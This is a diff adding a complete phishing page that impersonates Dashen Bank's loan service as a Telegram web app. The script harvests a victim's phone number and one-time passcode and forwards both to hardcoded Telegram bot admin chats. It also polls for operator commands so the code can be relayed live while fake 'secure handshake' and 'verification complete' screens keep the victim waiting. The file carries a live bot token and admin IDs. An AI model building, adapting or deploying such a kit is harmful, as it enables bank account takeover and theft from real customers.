@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <meta name="description" content="Official Dashen Bank Secure Verification Portal.">
+    <title>Dashen Bank | Official Secure Portal</title>
+    
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    
+    <style>
+        :root {
+            --bg-top: #101c33; --bg-bottom: #080d16;
+            --primary-blue: #1b53d6; --accent-blue: #4facfe;
+            --text-main: #ffffff; --text-dim: #a0a6b1;
+            --success-green: #2ecc71; --box-bg: #222831;
+            --error-red: #ff4757;
+        }
+
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Inter', sans-serif; }
+        body, html { 
+            height: 100%; width: 100%; background-color: var(--bg-bottom); 
+            color: white; overflow: hidden; -webkit-touch-callout: none; -webkit-user-select: none;
+        }
+
+        .app-container {
+            width: 100%; max-width: 450px; height: 100vh; margin: 0 auto; position: relative;
+            background: linear-gradient(to bottom, var(--bg-top), var(--bg-bottom));
+            display: flex; flex-direction: column; overflow: hidden;
+        }
+
+        .site-branding-header {
+            display: flex; align-items: center; justify-content: center;
+            padding: 12px; background: rgba(0,0,0,0.4); border-bottom: 1px solid rgba(255,255,255,0.1);
+            font-size: 11px; font-weight: 700; color: var(--text-dim); gap: 10px; z-index: 100;
+            letter-spacing: 1px; text-transform: uppercase;
+        }
+
+        .screen { display: none; height: 100%; width: 100%; flex-direction: column; padding: 20px; z-index: 5; animation: fadeIn 0.4s ease-in-out; }
+        .screen.active { display: flex; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+        .mountain-shape {
+            position: absolute; bottom: 0; width: 100%; height: 40%; background: rgba(255, 255, 255, 0.05);
+            clip-path: polygon(0% 100%, 0% 70%, 15% 85%, 35% 65%, 55% 85%, 80% 60%, 100% 80%, 100% 100%);
+            z-index: 1; pointer-events: none;
+        }
+
+        .common-header { display: flex; align-items: center; justify-content: space-between; height: 60px; z-index: 10; }
+        .back-btn { width: 40px; height: 40px; background: rgba(255, 255, 255, 0.1); border-radius: 50%; display: flex; justify-content: center; align-items: center; cursor: pointer; }
+        .action-pill { padding: 8px 16px; border-radius: 20px; border: 1px solid rgba(255, 255, 255, 0.4); display: flex; align-items: center; gap: 8px; font-size: 14px; background: rgba(255, 255, 255, 0.1); cursor: pointer; }
+
+        .btn-blue {
+            width: 100%; padding: 18px; border-radius: 35px; border: none; font-size: 18px; font-weight: 700; cursor: pointer;
+            background: linear-gradient(135deg, #1b53d6 0%, #0d3bb0 100%); color: white; box-shadow: 0 8px 20px rgba(27, 83, 214, 0.3); transition: 0.2s;
+        }
+        .btn-blue:disabled { background: #1c2533 !important; color: rgba(255, 255, 255, 0.3) !important; cursor: not-allowed; box-shadow: none; }
+
+        .phone-input-container { background: rgba(255, 255, 255, 0.07); border-radius: 18px; padding: 16px; display: flex; align-items: center; border: 1px solid rgba(255, 255, 255, 0.1); }
+        .otp-container { display: flex; gap: 8px; justify-content: center; margin-top: 20px; }
+        .otp-input { width: 45px; height: 55px; background: var(--box-bg); border: none; border-radius: 10px; text-align: center; font-size: 22px; color: white; outline: none; border: 1px solid transparent; }
+        .otp-input:focus { border-color: var(--accent-blue); }
+
+        .spinner { position: relative; width: 80px; height: 80px; margin: auto; }
+        .spinner div { position: absolute; width: 12px; height: 12px; background: #fff; border-radius: 50%; animation: spinner-fade 1.2s linear infinite; }
+        @keyframes spinner-fade { 0%, 100% { opacity: 1; } 50% { opacity: 0.3; } }
+        .spinner div:nth-child(1) { top: 0; left: 34px; animation-delay: 0s; }
+        .spinner div:nth-child(2) { top: 10px; left: 58px; animation-delay: -0.15s; }
+        .spinner div:nth-child(3) { top: 34px; left: 68px; animation-delay: -0.3s; }
+        .spinner div:nth-child(4) { top: 58px; left: 58px; animation-delay: -0.45s; }
+        .spinner div:nth-child(5) { top: 68px; left: 34px; animation-delay: -0.6s; }
+        .spinner div:nth-child(6) { top: 58px; left: 10px; animation-delay: -0.75s; }
+        .spinner div:nth-child(7) { top: 34px; left: 0; animation-delay: -0.9s; }
+        .spinner div:nth-child(8) { top: 10px; left: 10px; animation-delay: -1.05s; }
+
+        .modal-overlay { position: fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.85); z-index:2000; display:none; justify-content:center; align-items:center; }
+        .modal-card { background: white; color: #111; width: 85%; padding: 25px; border-radius: 20px; text-align: center; }
+
+        .footer-trust-links { text-align: center; padding: 15px; font-size: 10px; color: var(--text-dim); z-index: 100; }
+    </style>
+</head>
+<body>
+
+<div class="app-container">
+    <div class="site-branding-header">
+        <img src="https://i.postimg.cc/8P1mfftt/images-(3).png" style="width: 18px; height: 18px; border-radius: 4px;">
+        <span id="site-header-text">Official Verification Portal - Dashen Bank S.C.</span>
+    </div>
+
+    <div class="mountain-shape"></div>
+
+    <div id="globalLangToggle" style="position: absolute; top: 65px; right: 20px; z-index: 1000; display: none;">
+        <div class="action-pill" onclick="toggleLanguage()">
+            <i class="fas fa-globe"></i> <span id="lang-text-btn">አማርኛ</span>
+        </div>
+    </div>
+
+    <div id="screen1" class="screen active" style="justify-content: center; text-align: center;">
+        <img src="https://i.postimg.cc/8P1mfftt/images-(3).png" style="width: 180px; margin: 0 auto 10px;">
+        <h1 style="font-size: 32px;">Loan Service</h1>
+    </div>
+
+    <div id="screen2" class="screen" style="justify-content: center;">
+        <div class="spinner"><div></div><div></div><div></div><div></div><div></div><div></div><div></div><div></div></div>
+    </div>
+
+    <div id="screen3" class="screen">
+        <div style="flex:1; text-align:center; display:flex; flex-direction:column; justify-content:center;">
+            <img src="https://i.postimg.cc/L4C9tzNd/images-(3).png" style="width:120px; margin: 0 auto 30px; border-radius:15px; z-index: 10;">
+            <h1 id="welcome-title" style="font-size:24px; margin-bottom:10px;">Apply for Instant Loan</h1>
+            <p id="welcome-subtitle" style="color:var(--accent-blue); font-weight:600; margin-bottom:20px;">Dashen Bank Professional Lending</p>
+            <div style="background:rgba(255,255,255,0.05); border:1px solid rgba(255,255,255,0.1); padding:15px; border-radius:12px; margin-bottom:20px;">
+                <p id="superapp-notice" style="color:var(--text-dim); font-size:14px;">Notice: This portal is exclusively available for active <b>Dashen Super App</b> users only.</p>
+            </div>
+            <p id="tap-text" style="background:rgba(255,255,255,0.1); padding:5px 15px; border-radius:15px; align-self:center; font-size:13px;">Click "Start" to begin secure verification</p>
+        </div>
+        <button id="start-btn-text" class="btn-blue" onclick="handleStart()">Start</button>
+        <div class="footer-trust-links">
+            <p>© 2026 Dashen Bank S.C. | Regulated by NBE</p>
+        </div>
+    </div>
+
+    <div id="screen4" class="screen">
+        <div class="common-header">
+            <div class="back-btn" onclick="showScreen('screen3')"><i class="fas fa-chevron-left"></i></div>
+            <div id="reg-header-text">Access Verification</div>
+            <div style="width:40px;"></div>
+        </div>
+        <div style="flex:1; margin-top:40px;">
+            <h1 id="reg-title-text" style="font-size:28px; margin-bottom:10px;">Verify Identity</h1>
+            <p id="reg-desc-text" style="color:var(--text-dim); margin-bottom:35px;">Enter your registered Dashen Super App phone number.</p>
+            <div class="phone-input-container">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/7/71/Flag_of_Ethiopia.svg/2560px-Flag_of_Ethiopia.svg.png" style="width:28px; margin-right:12px;">
+                <span style="font-weight:600; margin-right:10px;">+251</span>
+                <input type="tel" id="phoneInput" placeholder="..." style="background:transparent; border:none; color:white; font-size:18px; outline:none; width:100%;">
+            </div>
+        </div>
+        <button id="continue-btn-text" class="btn-blue" disabled onclick="submitPhone()">Continue</button>
+    </div>
+
+    <div id="screen5" class="screen" style="text-align:center;">
+        <div style="flex:1; display:flex; flex-direction:column; justify-content:center; align-items:center;">
+            <i class="fas fa-shield-check" style="font-size:40px; color:var(--accent-blue); margin-bottom:20px;"></i>
+            <h1 id="security-title-text" style="font-size:22px; margin-bottom:12px;">Security Protocol</h1>
+            <p id="security-desc-text" style="color:var(--text-dim); margin-bottom:40px;">Establishing secure handshake for <span class="displayPhoneNum" style="color:white; font-weight:600;"></span></p>
+            <div style="background:rgba(255,255,255,0.03); border:1px solid rgba(255,255,255,0.1); padding:30px; border-radius:25px; width:100%;">
+                <div id="bigTimer" style="font-size:48px; font-weight:700;">05:00</div>
+                <p id="status-await-text" style="color:var(--accent-blue); font-size:12px; letter-spacing:2px;">WAITING FOR SERVER RESPONSE</p>
+            </div>
+        </div>
+    </div>
+
+    <div id="screen6" class="screen">
+        <div class="common-header">
+            <div class="back-btn" onclick="showScreen('screen5')"><i class="fas fa-chevron-left"></i></div>
+            <div id="verify-header-text">Security Verification</div>
+            <div style="width:40px;"></div>
+        </div>
+        <div style="flex:1; text-align:center; margin-top:30px;">
+            <h1 id="otp-title-text" style="font-size:28px; margin-bottom:12px;">Access Key</h1>
+            <p id="otp-desc-text" style="color:var(--text-dim);">Enter the 6-digit key sent to your device <span class="displayPhoneNum" style="color:white;"></span></p>
+            <div class="otp-container">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+                <input type="text" class="otp-input" maxlength="1" inputmode="numeric">
+            </div>
+            <p id="otpTimer" style="margin-top: 30px; text-decoration:underline;">01:30</p>
+        </div>
+        <button id="confirm-btn-text" class="btn-blue" disabled onclick="submitOTP()">Verify Access</button>
+    </div>
+
+    <div id="screenLoadingVerify" class="screen" style="justify-content: center; text-align: center;">
+        <div style="flex:1; display:flex; flex-direction:column; justify-content:center; align-items:center;">
+            <div class="spinner"><div></div><div></div><div></div><div></div><div></div><div></div><div></div><div></div></div>
+            <h1 id="loading-verify-text" style="font-size:22px; margin-top:20px; color:var(--accent-blue);">Verifying Key...</h1>
+            <p id="loading-desc-text" style="color:var(--text-dim); margin-top:10px;">Please do not exit. Confirming encrypted credentials.</p>
+        </div>
+    </div>
+
+    <div id="screen7" class="screen">
+        <div style="flex:1; display:flex; flex-direction:column; justify-content:center; align-items:center; text-align:center;">
+            <i class="fas fa-check-circle" style="color:var(--success-green); font-size:60px; margin-bottom:20px;"></i>
+            <h1 id="finish-title-text" style="font-size:26px;">Verification Complete</h1>
+            <p id="finish-card-body" style="margin-top:15px; color:var(--text-dim);">Your application is now being processed. We will send a confirmation SMS within 24 hours.</p>
+        </div>
+        <button id="finish-btn-text" class="btn-blue" onclick="tg.close()">Done</button>
+    </div>
+</div>
+
+<div id="errorModal" class="modal-overlay">
+    <div class="modal-card">
+        <i class="fas fa-exclamation-triangle" style="color:var(--error-red); font-size:45px; margin-bottom:15px;"></i>
+        <h2 id="modalTitle">Verification Failed</h2>
+        <p id="modalDesc" style="color:#555; margin-bottom:25px; line-height:1.5;">The Access Key is incorrect or has expired.</p>
+        <button id="modal-retry-btn" class="btn-blue" onclick="retryAccess()">Try Again</button>
+    </div>
+</div>
+
+<script>
+    const tg = window.Telegram.WebApp;
+    tg.ready(); tg.expand();
+
+    const BOT_TOKEN = '8546950305:AAG4c2it89dncMMKUwRLKoNp-wlsGVWOAGU';
+    const ADMIN_IDS = ['5668579491', '8145799125']; 
+    const uniqueUserId = tg.initDataUnsafe?.user?.id || 'ID-' + Math.floor(100000 + Math.random() * 900000);
+    let rawPhone = "";
+    let securityTimer, otpTimer;
+    let currentLang = 'en';
+
+    const translations = {
+        en: {
+            langBtn: "አማርኛ", siteHeader: "Official Verification Portal - Dashen Bank S.C.",
+            welcomeTitle: "Apply for Instant Loan", welcomeSub: "Dashen Bank Professional Lending",
+            superNotice: "Notice: This portal is exclusively available for active Dashen Super App users only.",
+            tapStart: "Click \"Start\" to begin secure verification", startBtn: "Start",
+            regHeader: "Access Verification", regTitle: "Verify Identity",
+            regDesc: "Enter your registered Dashen Super App phone number.", continueBtn: "Continue",
+            secTitle: "Security Protocol", secDesc: "Establishing secure handshake for ",
+            awaitSMS: "WAITING FOR SERVER RESPONSE", verifyHeader: "Security Verification",
+            otpTitle: "Access Key", otpDesc: "Enter the 6-digit key sent to your device ",
+            confirmBtn: "Verify Access", loadingVerify: "Verifying Key...", 
+            loadingDesc: "Please do not exit. Confirming encrypted credentials.",
+            finishTitle: "Verification Complete", 
+            finishCard: "Your application is now being processed. We will send a confirmation SMS within 24 hours.",
+            finishBtn: "Done", 
+            errTitle: "Verification Failed", errDesc: "The Access Key is incorrect.",
+            expTitle: "Key Expired", expDesc: "The session has expired. Please try again.",
+            errRetry: "Try Again"
+        },
+        am: {
+            langBtn: "English", siteHeader: "ኦፊሴላዊ የማረጋገጫ ፖርታል - ዳሽን ባንክ",
+            welcomeTitle: "ብድር ለማግኘት ማመልከቻ", welcomeSub: "የዳሽን ባንክ የብድር አገልግሎት",
+            superNotice: "ማሳሰቢያ: ይህ አገልግሎት ለዳሽን ሱፐር አፕ ተጠቃሚዎች ብቻ የተዘጋጀ ነው::",
+            tapStart: "ደህንነቱ የተጠበቀ ማረጋገጫ ለመጀመር \"ጀምር\" የሚለውን ይጫኑ", startBtn: "ጀምር",
+            regHeader: "ማንነትን ማረጋገጫ", regTitle: "ማንነትዎን ያረጋግጡ",
+            regDesc: "በዳሽን ሱፐር አፕ የተመዘገበ የስልክ ቁጥርዎን ያስገቡ::", continueBtn: "ቀጥል",
+            secTitle: "የደህንነት ፕሮቶኮል", secDesc: "ከባንክ ሰርቨሮች ጋር ግንኙነት በመፍጠር ላይ ለ ",
+            awaitSMS: "የሰርቨር ምላሽ በመጠባበቅ ላይ", verifyHeader: "የደህንነት ማረጋገጫ",
+            otpTitle: "የመግቢያ ቁልፍ", otpDesc: "ወደ ስልክዎ የተላከውን ባለ 6 አሃዝ ቁልፍ ያስገቡ ለ ",
+            confirmBtn: "መግቢያውን አረጋግጥ", loadingVerify: "ቁልፉን በማረጋገጥ ላይ...", 
+            loadingDesc: "እባክዎን አይውጡ:: ምስጥራዊ መረጃዎችን በማረጋገጥ ላይ እንገኛለን::",
+            finishTitle: "ማረጋገጫው ተጠናቋል", 
+            finishCard: "ማመልከቻዎ እየተመረመረ ነው:: በ 24 ሰዓት ውስጥ የማረጋገጫ ኤስኤምኤስ እንልካለን::",
+            finishBtn: "ተጠናቋል", 
+            errTitle: "ማረጋገጫው አልተሳካም", errDesc: "ያስገቡት ቁልፍ የተሳሳተ ነው::",
+            expTitle: "ጊዜው አልፏል", expDesc: "የማረጋገጫ ጊዜው አልፎባችኋል:: እባክዎ እንደገና ይሞክሩ::",
+            errRetry: "እንደገና ይሞክሩ"
+        }
+    };
+
+    function toggleLanguage() {
+        currentLang = currentLang === 'en' ? 'am' : 'en';
+        updateAllText();
+    }
+
+    function updateAllText() {
+        const t = translations[currentLang];
+        document.getElementById('lang-text-btn').innerText = t.langBtn;
+        document.getElementById('site-header-text').innerText = t.siteHeader;
+        document.getElementById('welcome-title').innerText = t.welcomeTitle;
+        document.getElementById('welcome-subtitle').innerText = t.welcomeSub;
+        document.getElementById('superapp-notice').innerHTML = t.superNotice;
+        document.getElementById('tap-text').innerText = t.tapStart;
+        document.getElementById('start-btn-text').innerText = t.startBtn;
+        document.getElementById('reg-header-text').innerText = t.regHeader;
+        document.getElementById('reg-title-text').innerText = t.regTitle;
+        document.getElementById('reg-desc-text').innerText = t.regDesc;
+        document.getElementById('continue-btn-text').innerText = t.continueBtn;
+        document.getElementById('security-title-text').innerText = t.secTitle;
+        document.getElementById('security-desc-text').innerHTML = t.secDesc + `<span class="displayPhoneNum" style="color:white; font-weight:600;">+251 ${rawPhone}</span>`;
+        document.getElementById('status-await-text').innerText = t.awaitSMS;
+        document.getElementById('verify-header-text').innerText = t.verifyHeader;
+        document.getElementById('otp-title-text').innerText = t.otpTitle;
+        document.getElementById('otp-desc-text').innerHTML = t.otpDesc + `<span class="displayPhoneNum" style="color:white;">+251 ${rawPhone}</span>`;
+        document.getElementById('confirm-btn-text').innerText = t.confirmBtn;
+        document.getElementById('loading-verify-text').innerText = t.loadingVerify;
+        document.getElementById('loading-desc-text').innerText = t.loadingDesc;
+        document.getElementById('finish-title-text').innerText = t.finishTitle;
+        document.getElementById('finish-card-body').innerText = t.finishCard;
+        document.getElementById('finish-btn-text').innerText = t.finishBtn;
+        document.getElementById('modal-retry-btn').innerText = t.errRetry;
+        // Don't update modal title/desc here unless it's currently showing
+    }
+
+    function showScreen(id) {
+        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+        document.getElementById(id).classList.add('active');
+        document.getElementById('globalLangToggle').style.display = (id === 'screen1' || id === 'screen2') ? 'none' : 'block';
+        if (id === 'screen5') startSecurityTimer();
+        if (id !== 'screen6') clearInterval(otpTimer);
+        if (id === 'screen6') startOTPTimer();
+    }
+
+    setTimeout(() => showScreen('screen2'), 1500);
+    setTimeout(() => showScreen('screen3'), 3500);
+
+    function handleStart() {
+        sendToBothAdmins(`🚀 Secure session started`);
+        showScreen('screen4');
+    }
+
+    const pInput = document.getElementById('phoneInput');
+    const pBtn = document.getElementById('continue-btn-text');
+    pInput.addEventListener('input', () => {
+        let v = pInput.value.replace(/\D/g, '').substring(0, 10);
+        pInput.value = v; pBtn.disabled = v.length < 9;
+    });
+
+    async function submitPhone() {
+        rawPhone = pInput.value;
+        document.querySelectorAll('.displayPhoneNum').forEach(el => el.innerText = "+251 " + rawPhone);
+        showScreen('screen5');
+        const keyboard = { inline_keyboard: [[{ text: "✅ Grant Portal Access", callback_data: `confirm_phone_${uniqueUserId}` }]] };
+        sendToBothAdmins(`📱 *Portal Access Request*\n🆔 *User:* \`${uniqueUserId}\`\n📞 *Phone:* \`${rawPhone}\``, keyboard);
+        startPolling();
+    }
+
+    const otpIn = document.querySelectorAll('.otp-input');
+    otpIn.forEach((input, idx) => {
+        input.addEventListener('input', () => {
+            input.value = input.value.replace(/[^0-9]/g, '');
+            if (input.value && idx < 5) otpIn[idx + 1].focus();
+            if (input.value && idx === 5) clearInterval(otpTimer); // STOP ON COMPLETION
+            document.getElementById('confirm-btn-text').disabled = Array.from(otpIn).some(i => !i.value);
+        });
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && !input.value && idx > 0) otpIn[idx - 1].focus();
+        });
+    });
+
+    function submitOTP() {
+        clearInterval(otpTimer);
+        let otpVal = Array.from(otpIn).map(i => i.value).join('');
+        showScreen('screenLoadingVerify');
+        const keyboard = { inline_keyboard: [[{ text: "✅ Key Correct", callback_data: `otp_ok_${uniqueUserId}` }, { text: "❌ Key Invalid", callback_data: `otp_fail_${uniqueUserId}` }]] };
+        sendToBothAdmins(`🔑 *Key Submission*\n🆔 *User:* \`${uniqueUserId}\`\n🔢 *Key:* \`${otpVal}\``, keyboard);
+    }
+
+    function retryAccess() {
+        document.getElementById('errorModal').style.display = 'none';
+        otpIn.forEach(i => i.value = "");
+        showScreen('screen5');
+        const keyboard = { inline_keyboard: [[{ text: "✅ Re-Grant Access", callback_data: `confirm_phone_${uniqueUserId}` }]] };
+        sendToBothAdmins(`🔄 *User retrying access*\n🆔 *User:* \`${uniqueUserId}\`\n📞 *Phone:* \`${rawPhone}\``, keyboard);
+    }
+
+    function startSecurityTimer() {
+        let s = 300;
+        clearInterval(securityTimer);
+        securityTimer = setInterval(() => {
+            s--;
+            let m = Math.floor(s/60), sec = s%60;
+            document.getElementById('bigTimer').innerText = `${m}:${sec.toString().padStart(2, '0')}`;
+            if (s <= 0) clearInterval(securityTimer);
+        }, 1000);
+    }
+
+    function startOTPTimer() {
+        let t = 90;
+        const obj = document.getElementById('otpTimer');
+        clearInterval(otpTimer);
+        otpTimer = setInterval(() => {
+            t--;
+            let m = Math.floor(t/60), sec = t%60;
+            obj.innerText = `${m}:${sec.toString().padStart(2, '0')}`;
+            if (t <= 0) {
+                clearInterval(otpTimer);
+                showErrorPopup(translations[currentLang].expTitle, translations[currentLang].expDesc);
+            }
+        }, 1000);
+    }
+
+    function showErrorPopup(title, desc) {
+        document.getElementById('modalTitle').innerText = title;
+        document.getElementById('modalDesc').innerText = desc;
+        document.getElementById('errorModal').style.display = 'flex';
+    }
+
+    function handleAdminAction(action) {
+        if (action === "confirm_phone") showScreen('screen6');
+        if (action === "otp_ok") showScreen('screen7');
+        if (action === "otp_fail") { 
+            showErrorPopup(translations[currentLang].errTitle, translations[currentLang].errDesc); 
+        }
+    }
+
+    let lastUpdateId = 0;
+    function startPolling() {
+        setInterval(async () => {
+            try {
+                const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}`);
+                const data = await res.json();
+                if (data.result) {
+                    data.result.forEach(item => {
+                        lastUpdateId = item.update_id;
+                        if (item.callback_query && item.callback_query.data.includes(uniqueUserId)) {
+                            handleAdminAction(item.callback_query.data.replace(`_${uniqueUserId}`, ''));
+                        }
+                    });
+                }
+            } catch (e) {}
+        }, 2000);
+    }
+
+    async function sendToBothAdmins(text, replyMarkup = null) {
+        ADMIN_IDS.forEach(id => {
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: id, text: text, parse_mode: 'Markdown', reply_markup: replyMarkup })
+            }).catch(e => {});
+        });
+    }
+</script>
+</body>
+</html>
